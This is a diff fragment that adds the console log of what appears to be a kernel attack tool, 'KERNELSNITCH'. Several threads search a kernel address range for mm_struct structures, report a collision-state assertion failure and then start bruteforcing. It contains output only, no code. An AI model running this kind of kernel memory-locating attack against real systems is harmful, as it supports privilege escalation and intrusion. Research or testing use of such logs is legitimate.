+[21:02:41.078] [*] [  2] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[21:02:41.078] [*] [  4] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[21:02:41.078] [*] [  3] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[21:02:41.079] [*] [  6] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[21:02:41.079] [*] [  5] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[21:02:41.079] [*] [  7] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[31m[-] [0m[detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+[21:02:41.172] [-] [detected] assert((ks->state == KERNELSNITCH_COLLISIONS_FOUND)): wrong state
+
+[33m[*] [0mstart bruteforcing
+[21:02:41.184] [*] start bruteforcing
+
+[33m[*] [0m[  1] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+[21:02:41.192] [*] [  1] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
+[21:02:41.194] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff8040000000]
+
